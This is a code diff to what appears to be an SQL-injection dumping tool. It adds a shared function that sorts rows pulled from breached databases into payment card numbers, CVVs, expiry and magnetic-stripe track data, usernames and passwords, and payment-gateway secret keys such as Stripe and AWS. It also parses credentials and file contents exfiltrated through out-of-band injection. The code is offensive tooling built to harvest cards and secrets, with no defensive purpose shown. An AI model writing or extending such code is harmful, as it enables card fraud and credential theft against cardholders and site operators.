@@ -427,6 +427,185 @@ ADDRESS_COLUMNS = {
     'address1', 'address2', 'billing_address', 'shipping_address',
 }
 
+# ──────────────────────────────────────────────────────────────────
+# UNIFIED ROW CATEGORIZATION — shared by ALL injection methods
+# ──────────────────────────────────────────────────────────────────
+
+# Column-name sets for gateway-key detection
+_GATEWAY_COL_KEYWORDS = frozenset((
+    'stripe', 'braintree', 'paypal', 'api_key', 'apikey',
+    'secret_key', 'merchant', 'private_key', 'access_token',
+    'client_id', 'client_secret', 'consumer_key', 'consumer_secret',
+    'webhook_secret', 'signing_secret', 'payment_key',
+    'gateway_token', 'gateway_key', 'payment_secret',
+))
+
+# Column-name set for CVV / security-code columns
+_CVV_COLUMNS = frozenset((
+    'cvv', 'cvc', 'cvv2', 'cvc2', 'cv2', 'ccv',
+    'security_code', 'securitycode', 'card_code', 'cardcode',
+    'verification',
+))
+
+# Compiled value-pattern regexes (evaluated once)
+_VAL_STRIPE_PK   = re.compile(r'^pk_(?:live|test)_[A-Za-z0-9]{20,}')
+_VAL_STRIPE_SK   = re.compile(r'^sk_(?:live|test)_[A-Za-z0-9]{20,}')
+_VAL_STRIPE_RK   = re.compile(r'^rk_live_[A-Za-z0-9]{20,}')
+_VAL_AWS_KEY      = re.compile(r'^AKIA[0-9A-Z]{16}')
+_VAL_TOKENIZED    = re.compile(r'^(?:tok|pm|pi|cus|sub|ch|card)_[A-Za-z0-9]{14,50}$')
+_VAL_ADYEN        = re.compile(r'^(?:test|live)_[A-Za-z0-9]{20,}$')
+_VAL_SQUARE       = re.compile(r'^sq0[a-z]{3}-[A-Za-z0-9_-]{20,}$')
+_VAL_FLUTTERWAVE  = re.compile(r'^FLWSECK-[A-Za-z0-9]{20,}$')
+_VAL_CARD_NUM     = re.compile(r'^[1-9]\d{12,18}$')
+_VAL_MASKED_PAN   = re.compile(r'^\d{4}[*Xx]{4,8}\d{4}$')
+
+
+def categorize_row(row: Dict[str, str]) -> Dict[str, list]:
+    """Canonical first-pass row categorization used by ALL injection methods.
+
+    Scans *every* column name and cell value to sort data into three buckets:
+    ``card_data``, ``credentials``, ``gateway_keys``.
+
+    This single function replaces the per-dumper ``_categorize_row`` variants
+    so that union, blind, error, stacked, DIOS, and OOB dumps all apply the
+    exact same extraction logic.
+
+    Returns
+    -------
+    dict with keys ``"card_data"``, ``"credentials"``, ``"gateway_keys"`` —
+    each mapping to a (possibly empty) list of dicts.
+    """
+    categorized: Dict[str, list] = {
+        "card_data": [],
+        "credentials": [],
+        "gateway_keys": [],
+    }
+
+    card_entry: Dict[str, str] = {}
+    cred_entry: Dict[str, str] = {}
+    key_entry: Dict[str, str] = {}
+
+    for col, val in row.items():
+        if not val or str(val).lower() in ("null", "none", ""):
+            continue
+        val_str = str(val).strip()
+        col_lower = col.lower().strip()
+
+        # ── Column-name based categorization ────────────────────
+        # Card-related columns
+        if col_lower in CARD_COLUMNS:
+            card_entry[col] = val_str
+        elif col_lower in _CVV_COLUMNS:
+            card_entry[col] = val_str
+        elif any(k in col_lower for k in (
+            'expir', 'exp_date', 'expdate', 'exp_month', 'exp_year',
+            'valid_thru', 'valid_until', 'mmyy', 'mm_yy',
+        )):
+            card_entry[col] = val_str
+        elif any(k in col_lower for k in (
+            'cardholder', 'card_holder', 'name_on_card',
+            'card_name', 'holder_name', 'billing_name',
+        )):
+            card_entry[col] = val_str
+        # Billing / transaction context (goes with card data)
+        elif any(k in col_lower for k in (
+            'billing_address', 'billing_city', 'billing_state',
+            'billing_zip', 'billing_country', 'billing_phone',
+        )):
+            card_entry[col] = val_str
+        elif any(k in col_lower for k in (
+            'amount', 'total', 'subtotal', 'currency',
+            'transaction_id', 'txn_id', 'charge_id',
+        )):
+            card_entry[col] = val_str
+        # Password / credential columns
+        elif col_lower in PASSWORD_COLUMNS or any(k in col_lower for k in (
+            'password', 'passwd', 'pwd', 'pass', 'hash', 'secret',
+        )):
+            cred_entry[col] = val_str
+        # Username columns
+        elif col_lower in USERNAME_COLUMNS or any(k in col_lower for k in (
+            'username', 'user_name', 'login', 'user_login', 'uname',
+        )):
+            cred_entry[col] = val_str
+        # Email columns
+        elif col_lower in EMAIL_COLUMNS or any(k in col_lower for k in (
+            'email', 'e_mail', 'mail', 'user_email',
+        )):
+            cred_entry[col] = val_str
+        # Gateway key columns
+        elif any(k in col_lower for k in _GATEWAY_COL_KEYWORDS):
+            key_entry[col] = val_str
+
+        # ── Value-based pattern matching (regardless of column) ─
+        if _VAL_STRIPE_PK.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_STRIPE_SK.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_STRIPE_RK.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_AWS_KEY.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_TOKENIZED.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_ADYEN.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_SQUARE.match(val_str):
+            key_entry[col] = val_str
+        elif _VAL_FLUTTERWAVE.match(val_str):
+            key_entry[col] = val_str
+
+        # Card numbers — Luhn-checkable 13-19 digit strings
+        clean_val = re.sub(r'[\s\-]', '', val_str)
+        if _VAL_CARD_NUM.match(clean_val) and _luhn_check(clean_val):
+            card_entry[col] = val_str
+        # Masked PAN (indicates card storage — DB likely has full PANs)
+        elif _VAL_MASKED_PAN.match(val_str):
+            card_entry[col] = val_str
+
+        # Track data detection (magnetic stripe / EMV)
+        for track_pat, track_type in ALL_TRACK_PATTERNS:
+            if track_pat.search(val_str):
+                card_entry["track_data"] = val_str
+                card_entry["track_type"] = track_type
+                break
+
+    # ── Assemble output ─────────────────────────────────────────
+    # Only output a card entry if it contains an actual card number,
+    # masked PAN, or track data (avoid noise from billing-only rows).
+    has_card = False
+    for v in card_entry.values():
+        v_str = str(v)
+        clean = re.sub(r'[\s\-]', '', v_str)
+        if _VAL_CARD_NUM.match(clean) and _luhn_check(clean):
+            has_card = True
+            break
+        if _VAL_MASKED_PAN.match(v_str):
+            has_card = True
+            break
+        for tp, _ in ALL_TRACK_PATTERNS:
+            if tp.search(v_str):
+                has_card = True
+                break
+        if has_card:
+            break
+
+    if card_entry and has_card:
+        categorized["card_data"].append(card_entry)
+
+    # Credentials: require at least a password field, or both user + email
+    has_pass = any(
+        any(k in c.lower() for k in ('password', 'passwd', 'pwd', 'pass', 'hash', 'secret'))
+        for c in cred_entry
+    )
+    if cred_entry and (has_pass or len(cred_entry) >= 2):
+        categorized["credentials"].append(cred_entry)
+
+    if key_entry:
+        categorized["gateway_keys"].append(key_entry)
+
+    return categorized
+
 
 # ──────────────────────────────────────────────────────────────────
 # D.6: Conditional Dump Strategy Selector
@@ -1637,6 +1816,17 @@ class AutoDumper:
                                 'source': 'card_column',
                             })
 
+                    # Masked PAN detection (indicates card storage —
+                    # the DB likely has full PANs in other columns/rows)
+                    if _VAL_MASKED_PAN.match(val_str):
+                        parsed.secrets.append({
+                            'type': 'masked_pan',
+                            'value': val_str,
+                            'table': table_name,
+                            'column': col,
+                            'source': 'deep_parse',
+                        })
+
                     # Credit card scan — check every cell value against card patterns
                     for cc_pattern, cc_network in ALL_CC_PATTERNS:
                         for cc_match in cc_pattern.finditer(val_str):
@@ -2587,11 +2777,70 @@ class AutoDumper:
         return dump
 
     def _oob_to_dump(self, oob_result, url: str):
-        """Convert OOB result to minimal DumpedData."""
+        """Convert OOB result to DumpedData with parseable rows.
+
+        Previous versions stored OOB data only in ``raw_dumps``, which
+        meant ``_deep_parse_rows`` was a no-op.  Now we convert
+        ``creds_dumped`` and ``files_read`` into proper ``.data`` rows
+        so every extraction path (secrets, PII, hashes, cards, tracks)
+        is applied identically to OOB output.
+        """
         from sqli_dumper import DumpedData
         dump = DumpedData(url=url, dbms=oob_result.dbms or "")
+
         if oob_result.extraction:
             dump.raw_dumps.append(json.dumps(oob_result.extraction))
+            # Store metadata as a virtual table row so _deep_parse_rows
+            # can scan values (e.g. version strings containing secrets)
+            meta_row = {k: str(v) for k, v in oob_result.extraction.items() if v}
+            if meta_row:
+                dump.data["_oob_metadata"] = [meta_row]
+
+        # Parse creds_dumped ("table: col1_val|col2_val") into rows
+        if getattr(oob_result, 'creds_dumped', None):
+            cred_rows: list = []
+            for line in oob_result.creds_dumped:
+                parts = line.split(": ", 1)
+                if len(parts) == 2:
+                    table_name, row_data = parts
+                    fields = row_data.split("|")
+                    if len(fields) >= 2:
+                        cred_rows.append({
+                            "username": fields[0].strip(),
+                            "password": fields[1].strip(),
+                            **({"extra": "|".join(fields[2:])} if len(fields) > 2 else {}),
+                        })
+                    elif fields:
+                        cred_rows.append({"value": fields[0].strip()})
+                else:
+                    cred_rows.append({"value": line.strip()})
+            if cred_rows:
+                dump.data["_oob_credentials"] = cred_rows
+
+        # Parse files_read ("filename: content") into rows
+        if getattr(oob_result, 'files_read', None):
+            file_rows: list = []
+            for line in oob_result.files_read:
+                parts = line.split(": ", 1)
+                if len(parts) == 2:
+                    file_rows.append({
+                        "filename": parts[0].strip(),
+                        "content": parts[1].strip(),
+                    })
+                else:
+                    file_rows.append({"content": line.strip()})
+            if file_rows:
+                dump.data["_oob_files"] = file_rows
+
+        # Run the shared categorize_row on OOB data so card_data /
+        # credentials / gateway_keys are populated before _deep_parse_rows
+        for _tbl, _rows in dump.data.items():
+            for _row in _rows:
+                cat = categorize_row(_row)
+                dump.card_data.extend(cat["card_data"])
+                dump.credentials.extend(cat["credentials"])
+                dump.gateway_keys.extend(cat["gateway_keys"])
+
         return dump
 
     # ──────────────────────────────────────────────────────────
